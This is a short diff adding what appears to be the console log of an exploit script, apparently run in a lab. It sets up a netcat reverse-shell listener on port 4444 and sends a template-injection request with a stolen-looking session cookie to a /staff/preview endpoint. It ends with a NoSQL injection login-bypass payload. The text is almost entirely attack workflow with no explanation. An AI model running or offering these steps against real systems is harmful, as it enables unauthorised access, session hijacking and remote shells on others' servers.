@@ -1,0 +1,15 @@
+your Listener IP (LHOST): 192.168.169.31
+Enter your Listener Port (LPORT): 4444
+Enter Target Host (no http): 10.48.162.248
+Enter Target Path (e.g., /settings): /staff/preview
+Enter POST Data (e.g., name=ghfg&password=jhgk): template=Dear+%3C%25%3D+guest+%25%3E%2C+your+Byte+Lotus+cabana+is+confirmed.
+Enter Session Cookie (e.g., connect.sid=...): connect.sid=s%3AizCBoL-d99Jj9JX22rtxA0Q_qsgY2QG_.iJAlDlzlwFEinvXy%2BXGgnhyJ6HSo3CTkqBRX6jZxnWw
+[+] Starting netcat listener on port 4444...
+Listening on 0.0.0.0 4444
+[+] Sending exploit to http://10.48.162.248/staff/preview
+[+] HTTP 200 returned.
+
+
+
+
+{"username":{"$gt": ""},"password":{"$gt": ""}}
